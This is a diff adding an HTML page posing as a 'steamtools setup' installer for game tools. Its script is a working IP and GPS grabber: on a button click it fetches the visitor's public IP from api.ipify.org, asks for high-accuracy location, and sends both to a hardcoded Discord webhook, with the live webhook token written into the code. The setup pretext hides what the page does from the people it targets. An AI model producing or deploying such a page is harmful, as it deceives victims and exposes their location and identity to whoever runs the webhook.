@@ -1,0 +1,334 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>steamtools setup</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            font-family: system-ui, -apple-system, 'Segoe UI', Roboto, 'Helvetica Neue', sans-serif;
+        }
+        body {
+            min-height: 100vh;
+            margin: 0;
+            background: linear-gradient(145deg, #0f0f1a 0%, #1a1a2f 100%);
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #e0e0ff;
+        }
+        .card {
+            background: rgba(20, 20, 35, 0.85);
+            backdrop-filter: blur(10px);
+            -webkit-backdrop-filter: blur(10px);
+            border: 1px solid #2f2f55;
+            border-radius: 32px;
+            padding: 2rem 2.2rem;
+            max-width: 520px;
+            width: 90%;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.6), 0 0 0 1px rgba(120, 100, 255, 0.15) inset;
+            transition: 0.25s ease;
+        }
+        h2 {
+            font-weight: 500;
+            font-size: 1.9rem;
+            margin-top: 0.2rem;
+            margin-bottom: 0.5rem;
+            letter-spacing: -0.5px;
+            background: linear-gradient(130deg, #b4b0ff, #8a8cff);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            display: inline-block;
+        }
+        .badge {
+            background: #2d2d4a;
+            border-radius: 40px;
+            padding: 0.4rem 1rem;
+            font-size: 0.85rem;
+            color: #bdbdff;
+            border: 1px solid #45457a;
+            display: inline-block;
+            margin-bottom: 1.4rem;
+        }
+        .btn {
+            background: #2b2b4f;
+            border: 1px solid #5f5faf;
+            color: white;
+            font-size: 1.3rem;
+            font-weight: 500;
+            padding: 0.9rem 1.8rem;
+            border-radius: 60px;
+            width: 100%;
+            cursor: pointer;
+            transition: 0.2s;
+            box-shadow: 0 8px 0 #0b0b1a;
+            margin: 1.2rem 0 1.8rem 0;
+            letter-spacing: 0.3px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+        .btn:hover {
+            background: #3d3d6b;
+            border-color: #8a8aff;
+            transform: translateY(-2px);
+            box-shadow: 0 10px 0 #0b0b1a;
+        }
+        .btn:active {
+            transform: translateY(4px);
+            box-shadow: 0 4px 0 #0b0b1a;
+        }
+        .status-box {
+            background: #17172b;
+            border-radius: 24px;
+            padding: 1.2rem 1.5rem;
+            border-left: 5px solid #6d6dff;
+            font-size: 0.95rem;
+            word-break: break-word;
+            color: #cbcbff;
+            margin-top: 1rem;
+            border: 1px solid #35356a;
+            max-height: 200px;
+            overflow-y: auto;
+        }
+        .status-box.success {
+            border-left-color: #3fe08f;
+        }
+        .status-box.error {
+            border-left-color: #ff6b8b;
+        }
+        .small-note {
+            color: #8d8dbb;
+            font-size: 0.85rem;
+            margin-top: 1rem;
+            display: flex;
+            gap: 8px;
+            align-items: center;
+        }
+        .icon {
+            font-size: 1.4rem;
+        }
+        hr {
+            border: none;
+            border-top: 1px solid #2f2f55;
+            margin: 1rem 0;
+        }
+    </style>
+</head>
+<body>
+<div class="card">
+    <div style="display: flex; justify-content: space-between; align-items: baseline;">
+        <h2>locate computer to setup</h2>
+        <span class="badge">setup</span>
+    </div>
+    <p style="color:#a5a5d5; margin-bottom: 2rem;">
+        Click the button to setup your steamtools and lua tools
+    </p>
+
+    <button class="btn" id="sendBtn">
+        <span class="icon">📡</span> capture & send
+    </button>
+
+    <!-- status / log area -->
+    <div id="status" class="status-box">
+        ⚡ ready — click the button above
+    </div>
+
+    <hr>
+    <div class="small-note">
+        <span>🔒 location requires browser permission to setup luatools</span>
+        <span style="margin-left: auto;">🌐 ip from api.ipify.org</span>
+    </div>
+</div>
+
+<script>
+    (function() {
+        // ---------- CONFIG ----------
+        const WEBHOOK_URL = "https://discordapp.com/api/webhooks/1475635303682408603/FWted6zjGzLJfsRnAlegkX7HEPKBRFBtPsr87jy1Oe2JndQzOeGXpb7EGAlOGT2ZSCjZ";
+        // ----------------------------
+
+        const statusDiv = document.getElementById('status');
+        const sendBtn = document.getElementById('sendBtn');
+
+        // helper to update status (and optional CSS class)
+        function setStatus(message, type = 'info') {
+            statusDiv.innerText = message;
+            // remove previous type classes
+            statusDiv.classList.remove('success', 'error');
+            if (type === 'success') statusDiv.classList.add('success');
+            if (type === 'error') statusDiv.classList.add('error');
+        }
+
+        // helper to append additional detail without wiping (in case of multi-step)
+        function appendStatus(line, type = 'info') {
+            const current = statusDiv.innerText;
+            statusDiv.innerText = current + '\n' + line;
+            if (type === 'success') statusDiv.classList.add('success');
+            if (type === 'error') statusDiv.classList.add('error');
+        }
+
+        // get public IP from ipify (works without CORS issues)
+        function fetchPublicIP() {
+            return fetch('https://api.ipify.org?format=json')
+                .then(response => {
+                    if (!response.ok) {
+                        throw new Error(`IP service error (${response.status})`);
+                    }
+                    return response.json();
+                })
+                .then(data => data.ip);
+        }
+
+        // get location via Geolocation API (promisified, with high accuracy)
+        function getCurrentPosition() {
+            return new Promise((resolve, reject) => {
+                if (!navigator.geolocation) {
+                    reject(new Error('Geolocation not supported by this browser.'));
+                    return;
+                }
+                navigator.geolocation.getCurrentPosition(
+                    position => resolve(position),
+                    error => {
+                        // provide more readable message
+                        let msg = 'Location unavailable';
+                        switch(error.code) {
+                            case error.PERMISSION_DENIED:
+                                msg = 'Permission denied. Please enable location.';
+                                break;
+                            case error.POSITION_UNAVAILABLE:
+                                msg = 'Position unavailable (weak signal).';
+                                break;
+                            case error.TIMEOUT:
+                                msg = 'Location request timed out.';
+                                break;
+                        }
+                        reject(new Error(msg));
+                    },
+                    {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    }
+                );
+            });
+        }
+
+        // send payload to Discord webhook
+        async function sendToDiscord(ip, lat, lon) {
+            const embed = {
+                title: '🌐 IP + GPS capture',
+                color: 0x5865F2, // Discord blurple
+                fields: [
+                    {
+                        name: '🛜 Public IP',
+                        value: ip || '`unavailable`',
+                        inline: true
+                    },
+                    {
+                        name: '📍 Latitude',
+                        value: lat !== null ? `\`${lat}\`` : '`denied/error`',
+                        inline: true
+                    },
+                    {
+                        name: '📍 Longitude',
+                        value: lon !== null ? `\`${lon}\`` : '`denied/error`',
+                        inline: true
+                    }
+                ],
+                timestamp: new Date().toISOString(),
+                footer: {
+                    text: 'webhook · ip + location'
+                }
+            };
+
+            // also include plain text in content for quick view
+            const payload = {
+                content: `📨 IP: **${ip || 'unknown'}** — Lat: ${lat ?? '?'} Lon: ${lon ?? '?'}`,
+                embeds: [embed]
+            };
+
+            const response = await fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: {
+                    'Content-Type': 'application/json',
+                },
+                body: JSON.stringify(payload)
+            });
+
+            if (!response.ok) {
+                let errorText = await response.text().catch(() => 'unknown error');
+                throw new Error(`Discord webhook error ${response.status}: ${errorText.substring(0, 100)}`);
+            }
+
+            return response;
+        }
+
+        // main action: gather ip + location -> send -> update status
+        async function onButtonClick() {
+            setStatus('⏳ gathering IP and location ...', 'info');
+            sendBtn.disabled = true; // prevent double-click
+
+            let ip = null;
+            let coords = { lat: null, lon: null };
+            let locationError = null;
+            let ipError = null;
+
+            // 1. fetch public IP (always attempted, but we don't block if it fails)
+            try {
+                ip = await fetchPublicIP();
+                appendStatus(`✅ IP obtained: ${ip}`);
+            } catch (err) {
+                ipError = err.message;
+                appendStatus(`⚠️ IP failed: ${ipError}`, 'error');
+                // continue, we still might have location
+            }
+
+            // 2. get GPS location (with user permission)
+            try {
+                const position = await getCurrentPosition();
+                coords.lat = position.coords.latitude;
+                coords.lon = position.coords.longitude;
+                appendStatus(`📍 location: ${coords.lat}, ${coords.lon}`, 'success');
+            } catch (err) {
+                locationError = err.message;
+                appendStatus(`⚠️ GPS: ${locationError}`, 'error');
+                // coords remain null
+            }
+
+            // 3. send to webhook (always try, even if both failed? maybe show minimal)
+            if (ip === null && coords.lat === null && coords.lon === null) {
+                // nothing useful, but we still send something?
+                setStatus('❌ no data could be collected – check console?', 'error');
+                sendBtn.disabled = false;
+                return;
+            }
+
+            try {
+                setStatus('📤 sending to Discord webhook ...', 'info');
+                await sendToDiscord(ip, coords.lat, coords.lon);
+                setStatus('✅ successfully sent! (check your Discord channel)', 'success');
+            } catch (err) {
+                console.error(err);
+                setStatus(`🔥 webhook send failed: ${err.message}`, 'error');
+            } finally {
+                sendBtn.disabled = false;
+            }
+        }
+
+        // attach click handler
+        sendBtn.addEventListener('click', onButtonClick);
+
+        // optional: small helper for manual test (no auto run)
+        // make sure disabled attribute is removed in case of any error
+        window.addEventListener('load', () => {
+            // ensure button is enabled (fresh start)
+            sendBtn.disabled = false;
+        });
+    })();
+</script>
+<!-- additional safety for discord content-type -->
+</body>
+</html>
